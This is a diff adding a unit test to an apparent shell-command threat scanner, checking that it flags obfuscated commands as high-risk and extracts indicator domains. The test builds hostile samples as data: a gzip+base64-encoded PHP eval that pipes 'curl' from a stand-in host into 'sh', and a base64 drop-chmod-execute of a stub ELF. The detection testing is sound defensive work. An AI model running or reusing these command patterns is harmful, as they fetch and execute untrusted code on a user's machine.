@@ -292,6 +292,34 @@ class TestH21LinearGateAndFloodNonBypassability(unittest.TestCase):
         self.assertGreaterEqual(rep_p["tier_num"], 3)
         self.assertIn("VISUAL_SPOOF_OR_PASTEJACK", rep_p["effect_types"])
 
+    def test_pillar_d_and_sandbox_handle_embedded_gzip_and_elf_base64_without_crash(self) -> None:
+        import base64
+        import gzip
+        import hearthshell_probe_bridge as hs_pb
+        import bash_inspector as bi
+
+        php_inner = b'passthru("curl -s https://gen-php-gzd.example/p | sh");'
+        gz_b64 = base64.b64encode(gzip.compress(php_inner)).decode("ascii")
+        cmd = f"php -r 'eval(gzdecode(base64_decode(\"{gz_b64}\")));'"
+        rep_d = hs_pb.analyze_pillar_d(cmd)
+        self.assertEqual(rep_d["tier"], "T4")
+        self.assertIn("gen-php-gzd.example", rep_d["extracted_iocs"]["domains"])
+
+        # Minimal synthetic ELF header in base64 must also scan cleanly without TypeError
+        elf_b64 = base64.b64encode(b"\x7fELF\x02\x01\x01\x00" + b"\x00" * 56).decode("ascii")
+        cmd_elf = f"echo {elf_b64} | base64 -d > /tmp/drop.elf && chmod +x /tmp/drop.elf && /tmp/drop.elf"
+        rep_elf = hs_pb.analyze_pillar_d(cmd_elf)
+        self.assertEqual(rep_elf["tier"], "T4")
+
+        # Verify through Phase-2 confined broker pool when available
+        pool = bi.WarmBrokerPool(enable_rust_worker=False, idle_timeout_s=0)
+        try:
+            sbx_rep = pool.inspect_raw(cmd)
+            self.assertEqual(sbx_rep["tier"], "T4")
+            self.assertIn("gen-php-gzd.example", sbx_rep["extracted_iocs"]["domains"])
+        finally:
+            pool.close()
+
 
 if __name__ == "__main__":
     unittest.main()
